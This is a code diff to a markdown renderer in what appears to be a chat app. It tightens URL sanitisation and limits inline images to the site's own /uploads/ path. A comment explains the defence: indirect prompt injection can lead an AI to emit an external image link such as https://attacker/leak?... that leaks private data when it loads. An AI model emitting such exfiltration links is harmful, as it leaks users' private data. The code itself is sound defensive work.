@@ -31,21 +31,39 @@ function escapeHtml(raw: string): string {
  */
 export function sanitizeUrl(rawHref?: string | null): string | null {
   if (!rawHref) return null;
-  // 移除不可见控制字符与首尾空白，防止绕过前缀匹配
+  // 移除不可见控制字符与空白，防止 javascript:\n 绕过
   const cleaned = rawHref.replace(/[\u0000-\u001F\u007F\s]+/g, '').trim();
   if (!cleaned) return null;
-  if (cleaned.startsWith('/') && !cleaned.startsWith('//')) {
-    return rawHref.trim();
+  // 禁止协议相对链接（//evil.com）
+  if (cleaned.startsWith('//')) {
+    return null;
+  }
+  if (cleaned.startsWith('/')) {
+    return cleaned;
   }
   try {
-    const parsed = new URL(cleaned, 'https://pulseim.invalid');
+    // 绝对 URL 不传入虚拟 base，彻底杜绝相对路径或 // 被解析为 https:
+    const parsed = new URL(cleaned);
     if (parsed.protocol === 'http:' || parsed.protocol === 'https:' || parsed.protocol === 'mailto:') {
-      return rawHref.trim();
+      return parsed.href;
     }
   } catch {
     return null;
   }
   return null;
+}
+
+function isSafeInlineMarkdownImage(url: string): boolean {
+  if (url.startsWith('/uploads/')) return true;
+  if (typeof window !== 'undefined') {
+    try {
+      const parsed = new URL(url, window.location.origin);
+      return parsed.origin === window.location.origin && parsed.pathname.startsWith('/uploads/');
+    } catch {
+      return false;
+    }
+  }
+  return false;
 }
 
 const marked = new Marked({
@@ -69,6 +87,12 @@ const marked = new Marked({
       const safeHref = sanitizeUrl(href);
       if (!safeHref) {
         return escapeHtml(text || '');
+      }
+      // 防 AI 间接 Prompt 注入通过外部 ![](https://attacker/leak?...) 自动发请求外带隐私：
+      // 仅允许本站 /uploads/ 图片内联加载，外部图片降级为可点击链接
+      if (!isSafeInlineMarkdownImage(safeHref)) {
+        const label = escapeHtml(text || safeHref);
+        return `<a href="${escapeHtml(safeHref)}" target="_blank" rel="noopener noreferrer">[外部图片: ${label}]</a>`;
       }
       const altAttr = escapeHtml(text || '');
       const titleAttr = title ? ` title="${escapeHtml(title)}"` : '';
